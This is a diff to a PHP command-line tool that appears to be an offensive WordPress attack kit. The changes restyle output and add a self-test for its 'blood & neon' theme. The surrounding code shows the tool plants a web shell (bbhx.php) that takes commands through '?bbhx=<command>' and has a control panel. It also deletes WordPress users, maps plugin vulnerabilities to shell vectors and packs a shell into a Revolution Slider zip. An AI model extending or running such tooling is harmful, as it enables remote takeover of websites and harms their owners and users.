@@ -187,14 +187,13 @@ function cmd_shell(Http $h, array $opts) {
         exit(1);
     }
     head('SHELL OK');
-    ok($shell['url']);
-    say(col('   type : ', 'br'), $shell['type'], 'w');
-    if (!empty($shell['user'])) say(col('   user : ', 'br'), $shell['user'], 'w');
     $si = shell_quick_info($h, $shell['url']);
-    if ($si) {
-        say(col('   info : ', 'br'), shell_info_line($si), 'w');
-        record('shell_info', $si);
-    }
+    $rows = ['shell' => $shell['url'], 'type' => $shell['type']];
+    if (!empty($shell['user'])) $rows['user'] = $shell['user'];
+    if ($si) $rows['info'] = shell_info_line($si);
+    bbhx_box('ACCESS GRANTED', $rows, 'g');
+    ok($shell['url']);
+    if ($si) record('shell_info', $si);
     dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
     $pkey = (string) ($shell['key'] ?? shell_state_key($h, $shell['url']));
     dim('panel: ' . shell_url_action($shell['url'], 'panel', ['k' => $pkey]));
@@ -921,6 +920,7 @@ function cmd_wpuserdel(Http $h, array $opts) {
 }
 
 function cmd_selftest() {
+    global $G;
     head('SELFTEST');
     // 1) version compare
     $a = version_compare('6.8', '6.8', '<=') && version_compare('6.9', '6.8', '>') && version_compare('2.4.1', '2.4', '>');
@@ -1166,6 +1166,24 @@ function cmd_selftest() {
         && auto_vector_map()['ics-calendar']['kind'] === 'info' && auto_vector_map()['locateandfilter']['kind'] === 'shell';
     $okAuto ? ok('auto plan OK (vektor vuln_db, filter --only/--skip, alias core/wp2shell, info-only vs shell vector)')
         : bad('auto plan: ' . json_encode([$slugAll, $en($planOnly), $en($planIcs), $en($planSkip)]));
+    // 6g) tema output (blood & neon): banner, col on/off, box/head
+    $Gc = $G['color']; $Gj = $G['json'];
+    $G['color'] = true; $G['json'] = false;
+    $banner = bbhx_banner(true);
+    $hasAnsi = has($banner, "\033[") && has($banner, 'W O R D P R E S S') && has($banner, 'v' . BBHX_VERSION) && has($banner, '█');
+    $colOn = col('x', 'r') === "\033[1;38;5;196mx\033[0m" && col('y', 'R') === "\033[1;38;5;160my\033[0m";
+    $boxOut = bbhx_box_text('ACCESS GRANTED', ['shell' => 'http://x/bbhx.php'], 'g');
+    $headOut = head_text('RECON');
+    $boxOk = has($boxOut, "\033[") && has($boxOut, 'ACCESS GRANTED') && has($boxOut, 'http://x/bbhx.php') && has($boxOut, '╔')
+        && has($headOut, "\033[") && has($headOut, 'RECON') && has($headOut, '▓▒░');
+    $G['color'] = false;
+    $boxPlain = bbhx_box_text('ACCESS DENIED', ['tip' => 'x'], 'r');
+    $bannerPlain = bbhx_banner(true);
+    $plainOk = !has($boxPlain, "\033[") && has($boxPlain, 'ACCESS DENIED') && !has($bannerPlain, "\033[") && has($bannerPlain, 'no trace');
+    $G['color'] = $Gc; $G['json'] = $Gj;
+    $okTheme = $hasAnsi && $colOn && $boxOk && $plainOk;
+    $okTheme ? ok('tema output OK (banner skull+logo, col 256 on/off, box ACCESS GRANTED/DENIED, head ▓▒░)')
+        : bad('tema output: ' . json_encode([$hasAnsi, $colOn, $boxOk, $plainOk]));
     // 7) revslider zip: cuma 1 entry revslider/<shell>
     $rz = revslider_zip_file('bbhx.php');
     $okRz = $rz && is_file($rz);
